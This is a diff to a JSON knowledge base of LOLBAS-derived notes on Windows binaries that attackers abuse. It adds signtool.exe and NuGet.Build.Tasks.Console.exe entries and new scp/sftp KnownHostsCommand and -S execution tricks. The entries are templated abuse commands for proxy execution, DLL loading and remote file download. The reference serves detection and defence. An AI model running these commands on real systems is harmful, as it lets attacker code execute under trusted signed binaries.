@@ -140690,6 +140690,7 @@
     "nmcap-exe",
     "ntdsutil-exe",
     "ntsd-exe",
+    "nuget-build-tasks-console-exe",
     "odbcad32-exe",
     "odbcconf-exe",
     "offlinescannershell-exe",
@@ -140745,6 +140746,7 @@
     "shdocvw-dll",
     "shell32-dll",
     "shimgvw-dll",
+    "signtool-exe",
     "sigverif-exe",
     "sqldumper-exe",
     "sqlps-exe",
@@ -143903,6 +143905,26 @@
    "backlinks": []
   },
   {
+   "id": "nuget-build-tasks-console-exe",
+   "title": "NuGet.Build.Tasks.Console.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/nuget-build-tasks-console-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# NuGet.Build.Tasks.Console.exe\n\nMicrosoft NuGet static-graph restore console used to evaluate project dependency graphs during restore; included with Visual Studio.\n\n## How attackers use it\n- **Execute** (T1127): The caller-controlled project defines `_CollectRestoreInputs`, or attaches a target with `BeforeTargets=\"_CollectRestoreInputs\"`, and uses` RoslynCodeTaskFactory` or `CodeTaskFactory` to compile and execute inline C# inside `NuGet.Build.Tasks.Console.exe`.\n  `NuGet.Build.Tasks.Console.exe \"RestoreRecursive=false\" \"C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Current\\Bin\\MSBuild.exe\" \"{PATH_ABSOLUTE:.csproj}\" \"TargetFramework=net472\"`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\<version>\\Community\\Common7\\IDE\\CommonExtensions\\Microsoft\\NuGet\\NuGet.Build.Tasks.Console.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
    "id": "odbcad32-exe",
    "title": "odbcad32.exe (LOLBin)",
    "type": "tool",
@@ -144810,7 +144832,7 @@
    "links": [
     "lolbins"
    ],
-   "body": "# scp.exe\n\nUsed for uploading or downloading files over SSH.\n\n## How attackers use it\n- **Execute** (T1202): Spawns specified command from `scp.exe` -> `ssh.exe`, even if no SSH server is running on localhost (or any other address specified).\n  `scp.exe -o ProxyCommand=\"{CMD}\" . localhost:.`\n- **Execute** (T1202): Spawns specified command from `scp.exe` -> `ssh.exe`, even if no SSH server is running on localhost (or any other address specified).\n  `scp.exe -S \"{CMD}\" . localhost:.`\n- **Execute** (T1218): Loads a DLL from an absolute path or SMB path into child process `ssh.exe` by abusing the `PKCS11Provider` option. The payload executes upon DLL load (`DllMain`) and requires exporting `C_GetFunctionList` to prevent premature termination by `scp.exe`.\n  `scp -o PKCS11Provider=\"{PATH_SMB:.dll}\" . win@github.com:.`\n\n## Normal locations\n- `C:\\Windows\\System32\\OpenSSH\\scp.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "body": "# scp.exe\n\nUsed for uploading or downloading files over SSH.\n\n## How attackers use it\n- **Execute** (T1202): Spawns specified command from `scp.exe` -> `ssh.exe`, even if no SSH server is running on localhost (or any other address specified).\n  `scp.exe -o ProxyCommand=\"{CMD}\" . localhost:.`\n- **Execute** (T1202): Spawns specified command from `scp.exe` -> `ssh.exe`, even if no SSH server is running on localhost (or any other address specified).\n  `scp.exe -S \"{CMD}\" . localhost:.`\n- **Execute** (T1218): Loads a DLL from an absolute path or SMB path into child process `ssh.exe` by abusing the `PKCS11Provider` option. The payload executes upon DLL load (`DllMain`) and requires exporting `C_GetFunctionList` to prevent premature termination by `scp.exe`.\n  `scp -o PKCS11Provider=\"{PATH_SMB:.dll}\" . win@github.com:.`\n- **Execute** (T1202): Executes a local command through the `KnownHostsCommand` option. `scp.exe` forwards `-o` options to its child `ssh.exe` process, which invokes KnownHostsCommand to retrieve host keys during key exchange prior to user authentication. Does not require `PermitLocalCommand` and executes before authentication completes. Note that `scp.exe` converts single backslashes to forward slashes when passing `-o` values to `ssh.exe`, so the path argument in `KnownHostsCommand` must use double backslashes (`\\\\`).\n  `scp.exe -o \"StrictHostKeyChecking=no\" -o \"KnownHostsCommand=C:\\\\Windows\\\\System32\\\\cmd.exe /c {CMD}\" . win@github.com:.`\n\n## Normal locations\n- `C:\\Windows\\System32\\OpenSSH\\scp.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -144951,7 +144973,7 @@
    "links": [
     "lolbins"
    ],
-   "body": "# Sftp.exe\n\nsftp.exe is a Windows command-line utility that uses the Secure File Transfer Protocol (SFTP) to securely transfer files between a local machine and a remote server.\n\n## How attackers use it\n- **Execute** (T1202): Spawns ssh.exe which in turn spawns the specified command line. See also this project's entry for ssh.exe.\n  `sftp -o ProxyCommand=\"{CMD}\" .`\n- **Execute** (T1202): Spawns ssh.exe which in turn spawns the specified command line. See also this project's entry for ssh.exe.\n  `sftp -D \"{CMD}\"`\n\n## Normal locations\n- `C:\\Windows\\System32\\OpenSSH\\sftp.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "body": "# Sftp.exe\n\nsftp.exe is a Windows command-line utility that uses the Secure File Transfer Protocol (SFTP) to securely transfer files between a local machine and a remote server.\n\n## How attackers use it\n- **Execute** (T1202): Spawns ssh.exe which in turn spawns the specified command line. See also this project's entry for ssh.exe.\n  `sftp -o ProxyCommand=\"{CMD}\" .`\n- **Execute** (T1202): Spawns ssh.exe which in turn spawns the specified command line. See also this project's entry for ssh.exe.\n  `sftp -D \"{CMD}\"`\n- **Execute** (T1202): Executes a command via the `-S` transport-program option. `sftp.exe` spawns the specified program directly (not through `ssh.exe`) using `CreateProcessW`, which does not search `%PATH%`, so an absolute path is required.\n  `sftp.exe -S \"C:\\Windows\\System32\\cmd.exe /c {CMD}\" localhost`\n- **Execute** (T1202): Executes a local command through the `KnownHostsCommand` option. `sftp.exe` forwards `-o` options to its child `ssh.exe` process, which invokes `KnownHostsCommand` to retrieve host keys during key exchange prior to user authentication. Does not require `PermitLocalCommand` and executes before authentication completes.\n  `sftp.exe -o \"StrictHostKeyChecking=no\" -o \"KnownHostsCommand=C:\\Windows\\System32\\cmd.exe /c {CMD}\" win@github.com`\n\n## Normal locations\n- `C:\\Windows\\System32\\OpenSSH\\sftp.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -145012,6 +145034,26 @@
     "lolbins"
    ],
    "body": "# Shimgvw.dll\n\nPhoto Gallery Viewer\n\n## How attackers use it\n- **Download** (T1105): Once executed, rundll32.exe will download the file at the URL in the command to INetCache. Can also be used with entrypoint 'ImageView_FullscreenA'.\n  `rundll32.exe c:\\Windows\\System32\\shimgvw.dll,ImageView_Fullscreen {REMOTEURL:.exe}`\n\n## Normal locations\n- `c:\\windows\\system32\\shimgvw.dll`\n- `c:\\windows\\syswow64\\shimgvw.dll`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "signtool-exe",
+   "title": "Signtool.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/signtool-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# Signtool.exe\n\nMicrosoft-signed Authenticode signing and verification tool. Included in the Windows SDK.\n\n## How attackers use it\n- **Execute** (T1127): Loads an arbitrary DLL into the Microsoft-signed `signtool` process via `/dlib`. The `/dmdf` file and the target argument are arbitrary.\n  `signtool sign /fd SHA256 /dlib \"{PATH:.dll}\" /dmdf \"{PATH}\" \"{PATH}\"`\n\n## Normal locations\n- `C:\\Program Files (x86)\\Windows Kits\\10\\bin\\<version>\\x64\\signtool.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
